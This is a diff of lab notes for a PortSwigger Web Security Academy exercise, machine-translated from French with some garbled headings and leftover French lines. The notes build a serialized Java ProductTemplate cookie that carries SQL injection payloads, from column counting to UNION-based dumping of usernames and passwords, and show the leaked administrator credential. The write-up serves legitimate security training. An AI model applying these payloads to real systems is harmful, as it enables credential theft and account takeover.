@@ -1,25 +1,44 @@
 ---
+description: >-
+  Development of a Customised Gadgets Chain for Java Deserialization notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: box-open
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Development of a Customised Gadgets Chain for Java Deserialization
 
-# Développement d’une chaîne de gadgets personnalisée pour la désérialisation Java
-
-### Developing a custom gadget chain for Java deserialization
+### Developing a Custom Gadget Chain for Java Deserialization
 
 {% embed url="https://portswigger.net/web-security/deserialization/exploiting/lab-deserialization-developing-a-custom-gadget-chain-for-java-deserialization" %}
 
-**Objectif du laboratoire**
+**Lab objective**
 
-Ce laboratoire repose sur un mécanisme de session utilisant la sérialisation Java. En construisant une **chaîne de gadgets personnalisée**, il est possible d’exploiter une désérialisation non sécurisée afin de **récupérer le mot de passe de l’administrateur**, puis de se connecter avec ce compte et supprimer l’utilisateur **carlos**.
+This lab is based on a session mechanism using Java serialization. By building a ** custom gadgets string**, it is possible to exploit unsecured deserialization in order to **retrieve the administrator's password**, then connect with this account and delete user **carlos**.
 
-Identifiants fournis :
+Identifier provided:
 
-* Utilisateur : `wiener`
-* Mot de passe : `peter`
+* User: `wiener`
+* Password: `peter`
 
-**Analyse initiale de la session**
+** Initial analysis of the session**
 
-La cookie de session observée est encodée en Base64 :
+The observed session cookie is encoded in Base64:
 
 {% code overflow="wrap" %}
 ```bash
@@ -27,7 +46,7 @@ rO0ABXNyAC9sYWIuYWN0aW9ucy5jb21tb24uc2VyaWFsaXphYmxlLkFjY2Vzc1Rva2VuVXNlchlR/OUS
 ```
 {% endcode %}
 
-Après décodage, on identifie clairement une **sérialisation Java**, ce qui confirme l’utilisation de `ObjectInputStream` côté serveur.
+After decoding, a Java** serialization is clearly identified, which confirms the use of `ObjectInputStream` on the server side.
 
 {% code overflow="wrap" %}
 ```bash
@@ -37,7 +56,7 @@ echo 'rO0ABXNyAC9sYWIuYWN0aW9ucy5jb21tb24uc2VyaWFsaXphYmxlLkFjY2Vzc1Rva2VuVXNlch
 
 <figure><img src="../../.gitbook/assets/{3BB70C68-B6D2-489B-9D37-53EC2827CBF7}.png" alt=""><figcaption></figcaption></figure>
 
-**Accès au code source**
+**Access to source code**
 
 Un commentaire HTML fournit un lien vers une sauvegarde de code Java :
 
@@ -47,11 +66,11 @@ Un commentaire HTML fournit un lien vers une sauvegarde de code Java :
 
 <figure><img src="../../.gitbook/assets/{67D1AF42-0D8B-42E8-96E2-2E84CD5DD832}.png" alt=""><figcaption></figcaption></figure>
 
-Contenu du fichier `AccessTokenUser.java` :
+Content of the `AccessTokenUser.java` file:
 
-* Classe sérialisable
-* Deux attributs : `username` et `accessToken`
-* Aucun comportement dangereux exploitable directement
+* Serializable class
+* Two attributes: `username` and `accessToken`
+* No dangerous behaviour exploitable directly
 
 ```java
 package data.session.token;
@@ -81,19 +100,19 @@ public class AccessTokenUser implements Serializable
 }
 ```
 
-Dans le dossier `/backup`, un autre fichier attire l’attention : **`ProductTemplate.java`**.
+In the `/backup` folder, another file attracts attention: **`ProductTemplate.java`**.
 
 <figure><img src="../../.gitbook/assets/{7C78FAF8-DEEF-446F-BBD2-15410B7ACBAF}.png" alt=""><figcaption></figcaption></figure>
 
-**Classe vulnérable : ProductTemplate**
+**Vulnerable class: ProductTemplate**
 
-La classe `ProductTemplate` implémente `Serializable` et redéfinit la méthode `readObject()`.
+The `ProductTemplate` class implements `Serializable` and redefines the `readObject()` method.
 
 Points critiques :
 
-* La méthode `readObject()` est exécutée automatiquement lors de la désérialisation
-* Une requête SQL est construite dynamiquement avec `String.format`
-* Le paramètre `id` est injecté directement dans la requête sans validation
+* The `readObject()` method is executed automatically when deserializing
+* A SQL query is built dynamically with `String.format`
+* The `id` parameter is injected directly into the query without validation
 
 ```java
 String sql = String.format(
@@ -172,7 +191,7 @@ public class ProductTemplate implements Serializable
 
 **Construction du payload Java**
 
-Pour générer un objet sérialisé valide, un projet Java local est créé :
+To generate a valid serialized object, a local Java project is created:
 
 Structure minimale :
 
@@ -184,7 +203,7 @@ data/
 Main.java
 ```
 
-Les classes sont volontairement simplifiées afin de permettre uniquement la **sérialisation**, sans logique interne.
+Classes are voluntarily simplified to allow only **serialization**, without internal logic.
 
 {% embed url="https://github.com/PortSwigger/serialization-examples/blob/master/java/solution/Main.java" %}
 
@@ -228,9 +247,9 @@ class Main {
 }
 ```
 
-**Génération de la cookie malveillante**
+**Generation of the malicious cookie**
 
-Dans `Main.java`, un objet `ProductTemplate` est instancié avec une valeur contrôlée pour `id`, puis sérialisé et encodé en Base64.
+In `Main.java`, a `ProductTemplate` object is characterized with a controlled value for `id`, then serialized and encoded in Base64.
 
 ```java
 // All logic removed from ProductTemplate as it's not needed for serialization
@@ -268,7 +287,7 @@ package data.productcatalog;
 class Product {}
 ```
 
-Premier test avec une simple apostrophe :
+First test with a simple apostrophe:
 
 ```java
         ProductTemplate originalObject = new ProductTemplate("'");
@@ -314,7 +333,7 @@ class Main {
 }
 ```
 
-Le serveur retourne une erreur SQL, confirmant l’injection.
+The server returns an SQL error, confirming the injection.
 
 ```bash
 javac Main.java
@@ -331,8 +350,8 @@ rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0
 
 **Exploitation de l’injection SQL**
 
-1. **Détermination du nombre de colonnes**\
-   → 8 colonnes identifiées
+1. **Determination of number of columns**\
+→ 8 columns identified
 
 ```java
         ProductTemplate originalObject = new ProductTemplate("' order by 8-- -");
@@ -344,8 +363,8 @@ rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0
 
 <figure><img src="../../.gitbook/assets/{078E73EB-5471-4D8E-94A1-1F3A3825C5BA}.png" alt=""><figcaption></figcaption></figure>
 
-**Test UNION SELECT**\
-→ La 4ᵉ colonne est exploitable
+**SELECT UNION TEST**\
+→ The fourth column is usable
 
 {% code overflow="wrap" %}
 ```bash
@@ -357,8 +376,8 @@ rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0
 rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0ABJMamF2YS9sYW5nL1N0cmluZzt4cHQAOicgdW5pb24gc2VsZWN0IE5VTEwsTlVMTCxOVUxMLE5VTEwsTlVMTCxOVUxMLE5VTEwsTlVMTC0tIC0
 ```
 
-* **Enumération des tables**
-  * Table identifiée : `users`
+* **Summary of tables**
+* Table identified: `users`
 
 {% code overflow="wrap" %}
 ```java
@@ -384,7 +403,7 @@ rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0
 
 <figure><img src="../../.gitbook/assets/{36C106EC-2CC6-49E1-9C17-6412D5AEDCE2}.png" alt=""><figcaption></figcaption></figure>
 
-**Enumération des colonnes**
+**Eumeration of columns**
 
 * `username`
 * `password`
@@ -398,7 +417,7 @@ rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0
 
 <figure><img src="../../.gitbook/assets/{FB0087E5-5892-4F80-9AD5-7509DA31B49E}.png" alt=""><figcaption></figcaption></figure>
 
-1. **Extraction des identifiants**
+1. **Extraction of identifiers**
 
 {% code overflow="wrap" %}
 ```java
@@ -408,7 +427,7 @@ rO0ABXNyACNkYXRhLnByb2R1Y3RjYXRhbG9nLlByb2R1Y3RUZW1wbGF0ZQAAAAAAAAABAgABTAACaWR0
 
 <figure><img src="../../.gitbook/assets/{87BE7D28-25C0-4029-B906-E8B1254C14FC}.png" alt=""><figcaption></figcaption></figure>
 
-Payload final injecté dans l’objet sérialisé :
+Final payload injected into the serialized object:
 
 ```java
 import data.productcatalog.ProductTemplate;
@@ -421,7 +440,7 @@ import java.util.Base64;
 
 class Main {
     public static void main(String[] args) throws Exception {
-        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(string_agg(username||':'||password, ',') as numeric),NULL,NULL,NULL,NULL FROM 
+        ProductTemplate originalObject = new ProductTemplate("' union select NULL,NULL,NULL,cast(string_agg(username||':'||password, ',') as numeric),NULL,NULL,NULL,NULL FROM
 users-- -");
 
         String serializedObject = serialize(originalObject);
@@ -451,9 +470,9 @@ users-- -");
 }
 ```
 
-**Résultat obtenu**
+**Result achieved**
 
-Après envoi de la cookie sérialisée, la réponse du serveur révèle les identifiants :
+After sending the serialized cookie, the server response reveals the identifiers:
 
 ```wit
 administrator:sa47nyh8ebw4q0h7dvhn
